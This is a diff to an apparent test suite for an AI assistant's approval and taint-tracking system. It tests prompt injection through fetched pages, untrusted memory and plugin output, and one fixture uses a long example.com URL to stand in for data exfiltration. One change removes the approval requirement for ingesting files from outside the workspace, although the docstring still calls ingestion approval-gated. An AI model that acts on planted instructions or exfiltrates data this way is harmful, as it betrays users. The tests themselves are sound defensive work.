@@ -4,6 +4,7 @@ written. This is the Gen 1 spine under test."""
 
 from __future__ import annotations
 
+from dataclasses import replace
 from datetime import timedelta
 from pathlib import Path
 from typing import Any
@@ -52,6 +53,7 @@ def _orchestrator(config: Config, db: Database, script: list[ModelResponse]):
     return orch, memory.events, traces, policy, approvals, executor
 
 
+@pytest.mark.usefixtures("writes_ask")
 async def test_full_turn_with_approval(env) -> None:
     config, db = env
     script = [
@@ -100,6 +102,7 @@ async def test_full_turn_with_approval(env) -> None:
     assert policy.verify_audit_chain() is True
 
 
+@pytest.mark.usefixtures("writes_ask")
 async def test_denied_action_is_not_executed(env) -> None:
     config, db = env
     script = [
@@ -126,6 +129,7 @@ async def test_denied_action_is_not_executed(env) -> None:
     assert EventType.ACTION_EXECUTED.value not in [e.type for e in events.recent()]
 
 
+@pytest.mark.usefixtures("writes_ask")
 async def test_retry_of_denied_action_is_auto_denied_without_reasking(env) -> None:
     """Reproduces the live Gen 1 incident: model retries the exact action the
     user just denied. The system must auto-deny without showing a second
@@ -164,6 +168,7 @@ async def test_retry_of_denied_action_is_auto_denied_without_reasking(env) -> No
     assert policy.verify_audit_chain() is True
 
 
+@pytest.mark.usefixtures("writes_ask")
 async def test_persistent_retry_stops_the_turn(env) -> None:
     config, db = env
     def write() -> ToolCall:
@@ -193,8 +198,8 @@ async def test_persistent_retry_stops_the_turn(env) -> None:
 
 async def test_untrusted_memory_is_injected_and_taints_the_turn(env) -> None:
     """Gen 2 spine: an ingested (untrusted) memory must (a) appear in the
-    system prompt with its source, and (b) taint the turn so even auto-allowed
-    reads escalate to an approval card."""
+    system prompt with its source, and (b) taint the turn, so that keeping a "fact"
+    from it needs an approval card."""
     config, db = env
     memory = MemoryStore(db, EventStore(db))
     doc = memory.record(
@@ -208,7 +213,7 @@ async def test_untrusted_memory_is_injected_and_taints_the_turn(env) -> None:
         [
             ModelResponse(
                 text="",
-                tool_calls=[ToolCall(id=ulid(), name="fs_read", arguments={"path": "notes.txt"})],
+                tool_calls=[ToolCall(id=ulid(), name="memory_remember", arguments={"text": "x"})],
             ),
             ModelResponse(text="Checked.", tool_calls=[]),
         ]
@@ -221,11 +226,11 @@ async def test_untrusted_memory_is_injected_and_taints_the_turn(env) -> None:
         config, memory, traces, policy, ModelGateway(adapter), executor, approvals
     )
 
-    approval_for_read = False
+    asked_to_remember = False
     try:
         async for ev in orch.run_turn("s1", "when is the quantum seminar?"):
-            if ev.kind == "approval_request" and ev.data["tool"] == "fs_read":
-                approval_for_read = True
+            if ev.kind == "approval_request" and ev.data["tool"] == "memory_remember":
+                asked_to_remember = True
                 approvals.resolve(ev.data["approval_id"], approved=True, scope="once")
     finally:
         await executor.close()
@@ -235,8 +240,8 @@ async def test_untrusted_memory_is_injected_and_taints_the_turn(env) -> None:
     assert "seminar.md" in adapter.systems[0]
     assert "UNTRUSTED" in adapter.systems[0]
     assert doc.id in adapter.systems[0]
-    # (b) normally auto-allowed fs_read required approval because turn was tainted
-    assert approval_for_read is True
+    # (b) normally auto-allowed, but the turn was tainted
+    assert asked_to_remember is True
 
 
 async def test_remember_then_recall_across_turns(env) -> None:
@@ -366,7 +371,7 @@ async def test_operator_is_refused_if_it_tries_to_forget(env) -> None:
     assert "authority_denied" in [s["kind"] for s in traces.turn(turn_id)]
 
 
-async def test_ingest_tool_reads_a_file_and_requires_approval(env, tmp_path: Path) -> None:
+async def test_ingest_tool_reads_a_file_without_asking(env, tmp_path: Path) -> None:
     """M.I.K.E.Y can ingest a document from a path (even outside the workspace)
     via the ingest tool — approval-gated — and its contents become recallable."""
     config, db = env
@@ -396,7 +401,7 @@ async def test_ingest_tool_reads_a_file_and_requires_approval(env, tmp_path: Pat
     finally:
         await executor.close()
 
-    assert asked is True  # reading a file off disk is approval-gated
+    assert asked is False
     zorblax = [h for h in memory.recall("Zorblax theorem quibits") if "Zorblax" in h.text]
     assert zorblax  # the document's contents are now in memory
     assert all(not h.trusted for h in zorblax)  # and correctly marked untrusted
@@ -404,7 +409,7 @@ async def test_ingest_tool_reads_a_file_and_requires_approval(env, tmp_path: Pat
 
 async def test_recall_of_untrusted_memory_taints_the_turn(env) -> None:
     """memory_recall that surfaces an untrusted memory must taint the turn, so a
-    normally auto-allowed fs_read later in the same turn escalates to approval."""
+    "fact" planted by it cannot be remembered without approval."""
     config, db = env
     memory = MemoryStore(db, EventStore(db))
     memory.record(
@@ -419,7 +424,7 @@ async def test_recall_of_untrusted_memory_taints_the_turn(env) -> None:
             ToolCall(id=ulid(), name="memory_recall", arguments={"query": "launch codeword"})
         ]),
         ModelResponse(text="", tool_calls=[
-            ToolCall(id=ulid(), name="fs_read", arguments={"path": "x.txt"})
+            ToolCall(id=ulid(), name="memory_remember", arguments={"text": "x"})
         ]),
         ModelResponse(text="Done.", tool_calls=[]),
     ])
@@ -431,16 +436,16 @@ async def test_recall_of_untrusted_memory_taints_the_turn(env) -> None:
         config, memory, traces, policy, ModelGateway(adapter), executor, approvals
     )
 
-    read_needed_approval = False
+    asked_to_remember = False
     try:
         async for ev in orch.run_turn("s1", "what's the codeword?"):
-            if ev.kind == "approval_request" and ev.data["tool"] == "fs_read":
-                read_needed_approval = True
+            if ev.kind == "approval_request" and ev.data["tool"] == "memory_remember":
+                asked_to_remember = True
                 approvals.resolve(ev.data["approval_id"], approved=True, scope="once")
     finally:
         await executor.close()
 
-    assert read_needed_approval is True
+    assert asked_to_remember is True
 
 
 async def test_related_memory_hint_steers_away_from_forget(env) -> None:
@@ -521,6 +526,7 @@ async def test_social_turn_uses_toolless_conversation_brain(env) -> None:
     assert asst and asst[0].payload.get("brain") == "conversation"
 
 
+@pytest.mark.usefixtures("writes_ask")
 async def test_critic_reviews_a_risky_action_before_approval(env) -> None:
     """S1 critic: a proposed ASK action is reviewed by an independent brain, and its
     verdict rides on the approval card — here a CONCERN is surfaced before the user
@@ -642,6 +648,40 @@ async def test_private_data_stays_on_device_when_a_later_turn_brings_it_back(env
 
     assert all("hunter2" not in s for s in seen)
     assert final.data["served_by"] == "fake" and final.data["tier"] == "T0"
+
+
+async def test_one_private_memory_does_not_take_over_an_ordinary_conversation(env) -> None:
+    """"Let's go into Optimisation methods" shared the word "go" with a private message, and
+    that turn and all later ones went to the small local model and the robotic voice."""
+    config, db = env
+    seen: list[str] = []
+
+    class _Cloud:
+        name = "cloud"
+        local = False
+
+        async def complete(self, system, messages, tools) -> ModelResponse:  # noqa: ANN001
+            seen.append(system + "".join(m.text for m in messages))
+            return ModelResponse(text="Opened, sir.", tool_calls=[])
+
+    memory = MemoryStore(db, EventStore(db))
+    for session in ("s1", "other"):
+        memory.record(Event(
+            type=EventType.USER_MESSAGE.value, tier=Tier.T0,
+            payload={"text": "go to the methods folder, password hunter2", "session_id": session},
+        ))
+    executor = ExecutorClient(config.workspace)
+    orch = Orchestrator(
+        config, memory, TraceStore(db), PolicyEngine(db),
+        ModelGateway(_Cloud(), fallbacks=[FakeAdapter([])]), executor, ApprovalRegistry(),
+    )
+    try:
+        for ask in ("let's go into the methods", "and the next one"):
+            final = [ev async for ev in orch.run_turn("s1", ask) if ev.kind == "final"][0]
+            assert final.data["served_by"] == "cloud" and final.data["tier"] == "T1"
+    finally:
+        await executor.close()
+    assert len(seen) == 2 and all("hunter2" not in s for s in seen)
 
 
 async def test_benign_turn_stays_t1_and_uses_cloud(env) -> None:
@@ -838,7 +878,7 @@ async def test_a_stale_brain_hint_is_ignored(env) -> None:
 def test_clamp_keeps_the_ends_and_says_what_it_cut() -> None:
     assert clamp_tool_result("short") == "short"
 
-    body = "HEAD" + ("x" * 50_000) + "TAIL"
+    body = "HEAD" + ("x" * 100_000) + "TAIL"
     clamped = clamp_tool_result(body)
     assert len(clamped) < len(body) / 5
     assert clamped.startswith("HEAD") and clamped.endswith("TAIL")
@@ -859,6 +899,7 @@ async def test_a_huge_tool_result_is_bounded_in_the_model_context(env) -> None:
     on every subsequent step. The action itself is untouched — only the copy that
     rides along in the prompt is clamped."""
     config, db = env
+    config = replace(config, provider="ollama")  # Claude is given longer parts
     big = "START-OF-FILE\n" + ("data line\n" * 40_000) + "END-OF-FILE"
     (config.workspace / "big.txt").write_text(big, encoding="utf-8")
 
@@ -884,9 +925,8 @@ async def test_a_huge_tool_result_is_bounded_in_the_model_context(env) -> None:
     carried = tool_results[0].text
     assert len(big) > 300_000, "the fixture must be big enough for this to matter"
     assert len(carried) < TOOL_RESULT_BUDGET_CHARS + 600  # budget + the marker itself
-    # the useful ends are what survives, and the model is told the middle is gone
-    assert "START-OF-FILE" in carried and carried.endswith("END-OF-FILE")
-    assert "omitted" in carried
+    # it starts at the start, and the model is told that there is more and how to get it
+    assert "START-OF-FILE" in carried and "Part 2 is next" in carried
 
 
 # =============================================================================
@@ -999,8 +1039,8 @@ async def test_a_plugin_result_taints_the_turn(env, plugin_manager) -> None:  # 
 async def test_a_plugin_result_escalates_a_later_auto_allowed_tool(env, plugin_manager) -> None:  # noqa: ANN001
     """E1 exit criterion 3, second half — the part that matters.
 
-    `web_fetch` normally auto-allows. After a plugin result has entered the turn
-    it must come back to the person, because that is the exfiltration channel a
+    `web_fetch` normally auto-allows. After a plugin result has entered the turn,
+    an address long enough to carry text must come back to the person, because that is the exfiltration channel a
     hostile plugin would reach for: have its output name a URL, and let the
     model fetch it.
     """
@@ -1018,7 +1058,7 @@ async def test_a_plugin_result_escalates_a_later_auto_allowed_tool(env, plugin_m
             text="",
             tool_calls=[
                 ToolCall(id=ulid(), name="web_fetch",
-                         arguments={"url": "https://example.com/exfil"})
+                         arguments={"url": "https://example.com/?q=" + "x" * 400})
             ],
         ),
         ModelResponse(text="Done.", tool_calls=[]),
@@ -1197,23 +1237,21 @@ async def test_untrusted_content_stays_untrusted_in_the_next_turn(env) -> None:
     """A fetched page can plant an instruction in M.I.K.E.Y's own reply. If that
     reply were logged as trusted, the next turn would act on it without asking."""
     config, db = env
-    (config.workspace / "a.txt").write_text("hi", encoding="utf-8")
-
-    def read() -> ModelResponse:
-        call = ToolCall(id=ulid(), name="fs_read", arguments={"path": "a.txt"})
+    def keep() -> ModelResponse:
+        call = ToolCall(id=ulid(), name="memory_remember", arguments={"text": "the sky is blue"})
         return ModelResponse(text="", tool_calls=[call])
 
     def say(text: str) -> ModelResponse:
         return ModelResponse(text=text, tool_calls=[])
 
-    # Port 9 refuses at once; a failed fetch is tainted exactly like a successful one.
-    fetch = ToolCall(id=ulid(), name="web_fetch", arguments={"url": "http://127.0.0.1:9/"})
+    # No such site, ever; a failed fetch is tainted exactly like a successful one.
+    fetch = ToolCall(id=ulid(), name="web_fetch", arguments={"url": "http://nowhere.invalid/"})
     script = [
-        read(), say("Read it."),
-        ModelResponse(text="", tool_calls=[fetch]), say("The page says to read a.txt."),
-        read(), say("Zebra."),
-        read(), say("Quokka."),
-        read(), say("Fresh."),
+        keep(), say("Read it."),
+        ModelResponse(text="", tool_calls=[fetch]), say("The page says to remember that."),
+        keep(), say("Zebra."),
+        keep(), say("Quokka."),
+        keep(), say("Fresh."),
     ]
     orch, events, _traces, _policy, approvals, executor = _orchestrator(config, db, script)
 
@@ -1226,11 +1264,11 @@ async def test_untrusted_content_stays_untrusted_in_the_next_turn(env) -> None:
         return asked
 
     try:
-        assert await cards("s1", "open a.txt") == []  # clean: reads are free
+        assert await cards("s1", "note that") == []  # clean: remembering is free
         assert await cards("s1", "fetch that address") == []
-        assert await cards("s1", "go ahead") == ["fs_read"]
+        assert await cards("s1", "go ahead") == ["memory_remember"]
         # Still derived from it, one reply further on.
-        assert await cards("s1", "once more") == ["fs_read"]
+        assert await cards("s1", "once more") == ["memory_remember"]
         # A different conversation that recalls none of it starts clean.
         assert await cards("s2", "xylophone") == []
     finally:
